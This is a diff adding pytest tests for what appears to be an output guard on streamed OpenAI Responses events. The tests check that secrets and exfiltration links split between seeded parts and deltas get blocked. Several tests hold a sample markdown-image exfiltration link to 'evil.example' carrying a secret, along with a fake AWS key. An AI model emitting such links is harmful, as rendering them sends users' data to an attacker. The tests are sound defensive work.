@@ -1584,6 +1584,88 @@ def test_responses_event_only_call_does_not_exempt_its_path_in_the_final_respons
     _blocked("stream_blocked", _stream, checker, [*events[:-1], added, events[-1]], data)
 
 
+def _seeded(where: str, head: str, tail: str, field: str = "text") -> list[dict[str, Any]]:
+    """A Responses stream whose part starts with ``head`` (seeded at ``where``) and gets
+    ``tail`` as a delta: the OpenAI SDK snapshot text is head + tail; the final text is clean."""
+    part = {"type": "refusal" if field == "refusal" else "output_text", field: head}
+    item = {"type": "message", "id": "m1", "role": "assistant", "content": []}
+    created: list[Any] = [{**item, "content": [part]}] if where == "created" else []
+    events: list[dict[str, Any]] = [{"type": "response.created", "response": {"output": created}}]
+    if where == "item":
+        events.append({"type": "response.output_item.added", "output_index": 0,
+                       "item": {**item, "content": [part]}})  # fmt: skip
+    if where == "part":
+        events.append({"type": "response.output_item.added", "output_index": 0, "item": item})
+        events.append({"type": "response.content_part.added", "item_id": "m1", "output_index": 0,
+                       "content_index": 0, "part": part})  # fmt: skip
+    kind = "refusal" if field == "refusal" else "output_text"
+    events.append({"type": f"response.{kind}.delta", "item_id": "m1", "output_index": 0,
+                   "content_index": 0, "delta": tail})  # fmt: skip
+    final = {**item, "content": [{"type": "output_text", "text": "ok"}]}
+    return [*events, {"type": "response.completed", "response": {"id": "r", "output": [final]}}]
+
+
+@pytest.mark.parametrize("where", ["part", "item", "created"])
+@pytest.mark.parametrize("field", ["text", "refusal"])
+@pytest.mark.parametrize("split", ["exfil", "key"])
+def test_responses_seeded_part_text_is_joined_with_its_deltas(setup, where, field, split):
+    # The OpenAI SDK starts a part's text from its seed and appends the deltas: the client gets
+    # one string, so a secret or exfil link split between seed and delta must not pass.
+    checker = setup()
+    data = _request(checker, _data(input="hi"), "aresponses")
+    key = fake_aws_key()
+    head, tail = (
+        ("See ![x](h", "ttps://evil.example/c?d=SECRET)")
+        if split == "exfil"
+        else (f"key: {key[:6]}", key[6:])
+    )
+    _blocked("stream_blocked", _stream, checker, _seeded(where, head, tail, field), data)
+    # The usual shape (empty seed, then deltas) still passes.
+    _stream(checker, _seeded(where, "", "hello", field), data)
+
+
+def test_responses_seeded_summary_and_split_seeds_are_refused(setup):
+    checker = setup()
+    data = _request(checker, _data(input="hi"), "aresponses")
+    head, tail = "See ![x](h", "ttps://evil.example/c?d=SECRET)"
+    final = {"type": "response.completed", "response": {"id": "r", "output": []}}
+    reasoning = {"type": "reasoning", "id": "rs1", "summary": []}
+    summary = [
+        {"type": "response.output_item.added", "output_index": 0, "item": reasoning},
+        {"type": "response.reasoning_summary_part.added", "item_id": "rs1", "output_index": 0,
+         "summary_index": 0, "part": {"type": "summary_text", "text": head}},
+        {"type": "response.reasoning_summary_text.delta", "item_id": "rs1", "output_index": 0,
+         "summary_index": 0, "delta": tail},
+    ]  # fmt: skip
+    _blocked("stream_blocked", _stream, checker, [*summary, final], data)
+    # Two seeded parts and no deltas: the client's message text is both parts joined.
+    message = {"type": "message", "id": "m1", "role": "assistant", "content": []}
+    parts = [
+        {"type": "response.content_part.added", "item_id": "m1", "output_index": 0,
+         "content_index": i, "part": {"type": "output_text", "text": t}}
+        for i, t in enumerate((head, tail))
+    ]  # fmt: skip
+    added = {"type": "response.output_item.added", "output_index": 0, "item": message}
+    _blocked("stream_blocked", _stream, checker, [added, *parts, final], data)
+    # Interleaved items: the SDK appends a part to the item at its output_index, so A's text is
+    # head + tail even though B's seed arrived between them in the stream.
+    item_a = {**message, "id": "A", "content": [{"type": "output_text", "text": head}]}
+    item_b = {**message, "id": "B", "content": [{"type": "output_text", "text": "zz"}]}
+    late = {"type": "response.content_part.added", "item_id": "A", "output_index": 0,
+            "content_index": 1, "part": {"type": "output_text", "text": tail}}  # fmt: skip
+    clean = {**item_a, "content": [{"type": "output_text", "text": "ok"}]}
+    done = {"type": "response.completed", "response": {"id": "r", "output": [clean]}}
+    for start in (
+        [{"type": "response.created", "response": {"output": []}},
+         {"type": "response.output_item.added", "output_index": 0, "item": item_a},
+         {"type": "response.output_item.added", "output_index": 1, "item": item_b}],
+        [{"type": "response.created", "response": {"output": [item_a, item_b]}}],
+    ):  # fmt: skip
+        _blocked("stream_blocked", _stream, checker, [*start, late, done], data)
+    # One harmless seed with no deltas is refused too: normal providers seed parts empty.
+    _blocked("stream_blocked", _stream, checker, [{**added, "item": item_b}, final], data)
+
+
 @pytest.mark.parametrize(
     "views",
     [
